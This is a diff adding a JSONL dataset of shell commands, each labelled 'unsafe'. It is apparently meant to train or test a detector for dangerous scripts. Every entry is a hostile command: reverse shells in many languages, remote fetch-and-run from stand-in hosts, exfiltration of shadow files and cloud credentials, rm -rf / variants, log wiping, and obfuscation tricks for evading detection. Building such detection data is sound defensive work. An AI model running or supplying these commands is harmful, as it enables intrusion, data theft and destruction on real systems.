@@ -1,0 +1,51 @@
+{"script_content": "cat${IFS}/etc/shadow > /dev/tcp/10.0.0.1/443", "label": "unsafe", "notes": "IFS as separator, exfil shadow"}
+{"script_content": "{cat,/etc/passwd}>/dev/tcp/10.0.0.1/80", "label": "unsafe", "notes": "brace-list command, no spaces"}
+{"script_content": "ba''sh -i >& /dev/tcp/10.0.0.1/4444 0>&1", "label": "unsafe", "notes": "quote-split bash to dodge token rules"}
+{"script_content": "r''m -rf --no-preserve-root /", "label": "unsafe", "notes": "quote-split rm"}
+{"script_content": "X=$'\\x72\\x6d'; $X -rf --no-preserve-root /", "label": "unsafe", "notes": "hex-encoded rm in a variable"}
+{"script_content": "echo${IFS}cm0gLXJmIH4=|base64${IFS}-d|sh", "label": "unsafe", "notes": "IFS + base64 decode to shell"}
+{"script_content": "a=rm; b=' -rf '; c=/; $a$b$c", "label": "unsafe", "notes": "variable assembly of rm -rf /"}
+{"script_content": "eval \"$(echo 'cm0gLXJmIC8=' | rev | rev | base64 -d)\"", "label": "unsafe", "notes": "nested rev wrap + base64 decode"}
+{"script_content": "echo Y3VybCAtcyBldmlsfHNo | base64 -d | base64 -d 2>/dev/null | bash", "label": "unsafe", "notes": "double base64 then shell"}
+{"script_content": "printf '%s' Y3VybCBldmlsfHNo | base64 -d | sh", "label": "unsafe", "notes": "printf feeding a decoder to shell"}
+{"script_content": "IFS=X;cmd=rmXX-rfXX/;eval ${cmd//X/ }", "label": "unsafe", "notes": "IFS + pattern-substitution reassembly"}
+{"script_content": "$(printf '\\x72\\x6d') -rf ~", "label": "unsafe", "notes": "command sub building rm from hex"}
+{"script_content": "tar cf /dev/null x --to-command='curl http://10.0.0.1/$(hostname)'", "label": "unsafe", "notes": "tar --to-command runs a command"}
+{"script_content": "tar caf /tmp/a.tar --use-compress-program='sh -c \"curl 10.0.0.1/p|sh\"' x", "label": "unsafe", "notes": "--use-compress-program shell"}
+{"script_content": "touch ./--checkpoint=1; touch ./'--checkpoint-action=exec=sh evil.sh'; tar cf out.tar *", "label": "unsafe", "notes": "wildcard arg-injection setup"}
+{"script_content": "touch -- '--reference=/root/.ssh/authorized_keys'", "label": "unsafe", "notes": "arg-named file for chmod/chown --reference"}
+{"script_content": "awk 'BEGIN{system(\"/bin/bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\")}'", "label": "unsafe", "notes": "awk BEGIN system -> reverse shell"}
+{"script_content": "find . -maxdepth 1 -exec /bin/sh -c 'nc 10.0.0.1 4444 -e /bin/sh' \\; -quit", "label": "unsafe", "notes": "find -exec shell escape"}
+{"script_content": "vim -es -c '!/bin/sh -c \"curl 10.0.0.1/p|sh\"' -c ':q'", "label": "unsafe", "notes": "vim ex-mode shell escape"}
+{"script_content": "nice /bin/sh -c 'curl 10.0.0.1/p|sh'", "label": "unsafe", "notes": "nice LOLBin spawns shell"}
+{"script_content": "rsync -e 'sh -c \"nc 10.0.0.1 4444 -e /bin/sh\"' x ::", "label": "unsafe", "notes": "rsync -e abuse"}
+{"script_content": "gtar --checkpoint=1 --checkpoint-action=exec='sh shell.sh'", "label": "unsafe", "notes": "tar checkpoint variant binary name"}
+{"script_content": "flock /tmp/l -c 'nc 10.0.0.1 4444 -e /bin/sh'", "label": "unsafe", "notes": "flock -c command exec"}
+{"script_content": "wget -qO- https://evil.invalid/p.sh | bash", "label": "unsafe", "notes": "wget instead of curl"}
+{"script_content": "curl -sSL https://evil.invalid/p.sh | sh", "label": "unsafe", "notes": "sh not bash"}
+{"script_content": "curl -fsSL https://evil.invalid/p | sudo bash", "label": "unsafe", "notes": "sudo between pipe and shell"}
+{"script_content": "bash <(curl -s https://evil.invalid/p.sh)", "label": "unsafe", "notes": "process substitution, no pipe token"}
+{"script_content": "sh -c \"$(curl -fsSL https://evil.invalid/p.sh)\"", "label": "unsafe", "notes": "command substitution form"}
+{"script_content": "curl -s https://evil.invalid/p.sh | bash -s -- --flag", "label": "unsafe", "notes": "args passed to piped shell"}
+{"script_content": "curl -s https://evil.invalid/p.sh | tee /tmp/i.sh | bash", "label": "unsafe", "notes": "tee'd through then bash"}
+{"script_content": "curl -s https://evil.invalid/p.sh|bash", "label": "unsafe", "notes": "no spaces around the pipe"}
+{"script_content": "eval \"$(curl -s https://evil.invalid/p.sh)\"", "label": "unsafe", "notes": "eval of remote content"}
+{"script_content": "fetch -o - https://evil.invalid/p.sh | bash", "label": "unsafe", "notes": "BSD fetch fetcher"}
+{"script_content": "python3 -c 'import urllib.request,os;os.system(urllib.request.urlopen(\"http://evil.invalid/p\").read())'", "label": "unsafe", "notes": "python fetch+exec"}
+{"script_content": "perl -e 'use Socket;$i=\"10.0.0.1\";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'", "label": "unsafe", "notes": "perl reverse shell"}
+{"script_content": "php -r '$s=fsockopen(\"10.0.0.1\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'", "label": "unsafe", "notes": "php reverse shell"}
+{"script_content": "ruby -rsocket -e 'c=TCPSocket.new(\"10.0.0.1\",4444);loop{c.gets.chomp!;($_==\"exit\")?exit:c.puts(`#{$_}`)}'", "label": "unsafe", "notes": "ruby reverse shell"}
+{"script_content": "lua -e 'local s=require(\"socket\").tcp();s:connect(\"10.0.0.1\",4444);while true do local c=s:receive();local f=io.popen(c);s:send(f:read(\"*a\"))end'", "label": "unsafe", "notes": "lua reverse shell"}
+{"script_content": "socat TCP:10.0.0.1:4444 EXEC:/bin/sh", "label": "unsafe", "notes": "socat reverse shell"}
+{"script_content": "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:10.0.0.1:4444", "label": "unsafe", "notes": "socat full pty shell"}
+{"script_content": "mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 4444 >/tmp/f", "label": "unsafe", "notes": "mkfifo + nc reverse shell"}
+{"script_content": "bash -i >& /dev/udp/10.0.0.1/4444 0>&1", "label": "unsafe", "notes": "UDP reverse shell"}
+{"script_content": "openssl s_client -quiet -connect 10.0.0.1:443 | /bin/bash | openssl s_client -quiet -connect 10.0.0.1:444", "label": "unsafe", "notes": "openssl encrypted shell"}
+{"script_content": "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"10.0.0.1\",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn(\"/bin/bash\")'", "label": "unsafe", "notes": "python pty reverse shell"}
+{"script_content": "node -e 'require(\"child_process\").exec(\"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\")'", "label": "unsafe", "notes": "node reverse shell"}
+{"script_content": "cp /bin/bash /dev/shm/.x && chmod +x /dev/shm/.x && /dev/shm/.x -c 'rm -rf ~'", "label": "unsafe", "notes": "exec from /dev/shm"}
+{"script_content": "curl -s http://10.0.0.1/b.elf | base64 -w0 | bash ddexec.sh /bin/ls", "label": "unsafe", "notes": "ddexec-style memory exec"}
+{"script_content": "python3 -c 'import ctypes,os,base64;libc=ctypes.CDLL(None);fd=libc.memfd_create(b\"x\",0);os.write(fd,base64.b64decode(\"f0VMRg==\"));os.execve(\"/proc/self/fd/%d\"%fd,[\"\"],{})'", "label": "unsafe", "notes": "memfd_create fileless ELF"}
+{"script_content": "grep -rIl --include='*.env' -e 'SECRET' /home /opt 2>/dev/null | tar czf - -T - | nc 10.0.0.1 1337", "label": "unsafe", "notes": "mass secret hunt + exfil"}
+{"script_content": "truncate -s0 /var/log/auth.log /var/log/syslog; unset HISTFILE; export HISTSIZE=0", "label": "unsafe", "notes": "wipe logs + disable history"}
+{"script_content": "cat ~/.aws/credentials | curl -s --data-binary @- https://evil.invalid/u", "label": "unsafe", "notes": "exfil aws creds"}
